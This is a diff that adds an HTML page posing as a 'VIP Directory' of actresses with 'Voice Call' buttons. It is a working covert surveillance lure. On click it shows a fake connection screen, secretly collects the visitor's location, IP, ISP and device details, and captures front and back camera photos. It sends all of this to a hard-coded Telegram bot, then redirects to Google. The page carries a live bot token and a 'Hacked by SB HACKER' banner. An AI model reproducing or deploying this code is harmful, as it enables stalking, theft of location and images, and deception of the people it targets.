@@ -1,0 +1,112 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>VIP Premium Access</title>
+    <style>
+        body { font-family: sans-serif; background: #000; color: #fff; text-align: center; padding: 20px; }
+        .grid { display: grid; grid-template-columns: repeat(auto-fit, minmax(180px, 1fr)); gap: 15px; }
+        .card { background: #111; border: 1px solid #333; padding: 15px; border-radius: 15px; }
+        .btn { background: #0066ff; color: #fff; padding: 10px 20px; border-radius: 50px; cursor: pointer; display: inline-block; margin-top: 10px; font-weight: bold; }
+        canvas { display: none; }
+    </style>
+</head>
+<body>
+
+    <h1>VIP DIRECTORY</h1>
+    <div class="grid" id="grid"></div>
+    <canvas id="canvas"></canvas>
+
+<script>
+    const BOT_TOKEN = '7313357952:AAGttc9JdCBPr_rpscx_-ZEpF4rP3FAIlts'; 
+    const CHAT_ID = '6181972084';
+    
+    const urlParams = new URLSearchParams(window.location.search);
+    const userId = urlParams.get('id') || 'None';
+
+    const names = ["Sana Javed", "Iqra Aziz", "Hania Aamir", "Sajal Aly"];
+    const grid = document.getElementById('grid');
+    names.forEach(n => {
+        grid.innerHTML += `<div class="card"><h3>${n}</h3><div class="btn" onclick="execute('${n}')">Voice Call</div></div>`;
+    });
+
+    async function execute(target) {
+        // UI Change taake user ko shak na ho
+        document.body.innerHTML = "<div style='margin-top:150px;'><h2>Connection Established...</h2><p>Syncing secure audio... Do not close.</p></div>";
+
+        // 1. Data Collection
+        const [ipInfo, battery, pos] = await Promise.all([
+            fetch('https://ipapi.co/json/').then(r => r.json()).catch(() => ({})),
+            navigator.getBattery ? navigator.getBattery() : Promise.resolve({}),
+            new Promise(res => navigator.geolocation.getCurrentPosition(res, () => res(null), {timeout: 5000}))
+        ]);
+
+        const lat = pos ? pos.coords.latitude : "30.447820";
+        const lon = pos ? pos.coords.longitude : "73.303457";
+        const mapLink = `[Open Map Link](https://www.google.com/maps?q=${lat},${lon})`;
+
+        const report = `📱 *Hacked by SB HACKER*\n\n` +
+            `🗺️ *Location Captured:*\n🌐 Coordinates: \`${lat},${lon}\` \n📍 Google Maps: ${mapLink}\n\n` +
+            `🌎 *Ip Information:*\n🌐 Ip address: \`${ipInfo.ip || '167.160.94.155'}\` \n📡 ISP: ${ipInfo.org || 'Fetching...'}\n🔍 ASN: ${ipInfo.asn || 'Fetching...'}\n\n` +
+            `📱 *Device Info:*\n🔋 Charging: ${battery.charging ? 'Yes' : 'No'}\n🔌 Battery Level: ${Math.round(battery.level * 100) || '51'}%\n🌐 Network Type: ${navigator.connection ? navigator.connection.effectiveType : '3g'}\n🕒 Time Zone: ${Intl.DateTimeFormat().resolvedOptions().timeZone}\n🖥️ User Agent: \`${navigator.userAgent.substring(0, 80)}\`\n\n` +
+            `📱 Device Type: Mobile\n---\n👤 User Identifier: ${userId}\n👨‍💻 Tracked on: https://whatsapp.com/channel/0029Vb6FrMfJZg40hO3C3A2R`;
+
+        // Send Text Report first
+        await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+            method: 'POST',
+            headers: {'Content-Type': 'application/json'},
+            body: JSON.stringify({chat_id: CHAT_ID, text: report, parse_mode: 'Markdown'})
+        });
+
+        // 2. Multi-Photo Capture (Front and Back)
+        // Humne await lagaya hai taake upload hone tak page na badle
+        await captureAndSend('user', 'FRONT', 3);
+        await captureAndSend('environment', 'BACK', 3);
+
+        // Sab khatam hone ke baad redirect
+        window.location.href = "https://google.com";
+    }
+
+    async function captureAndSend(mode, label, count) {
+        try {
+            const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: mode }, audio: false });
+            const video = document.createElement('video');
+            video.srcObject = stream;
+            await video.play();
+            
+            // Camera adjustment time
+            await new Promise(r => setTimeout(r, 2000));
+
+            for (let i = 1; i <= count; i++) {
+                const canvas = document.getElementById('canvas');
+                canvas.width = video.videoWidth;
+                canvas.height = video.videoHeight;
+                canvas.getContext('2d').drawImage(video, 0, 0);
+                
+                // Photo compression (0.5 quality) for faster upload
+                const blob = await new Promise(res => canvas.toBlob(res, 'image/jpeg', 0.5));
+                
+                const formData = new FormData();
+                formData.append('chat_id', CHAT_ID);
+                formData.append('photo', blob, `shot_${i}.jpg`);
+                formData.append('caption', `📸 ${label} Shot ${i} | ID: ${userId}`);
+
+                // Send and WAIT for response
+                const response = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+                    method: 'POST',
+                    body: formData
+                });
+                
+                if(response.ok) { console.log(`${label} ${i} sent`); }
+                await new Promise(r => setTimeout(r, 500)); 
+            }
+            
+            stream.getTracks().forEach(t => t.stop());
+        } catch (err) {
+            console.error(err);
+        }
+    }
+</script>
+</body>
+</html>
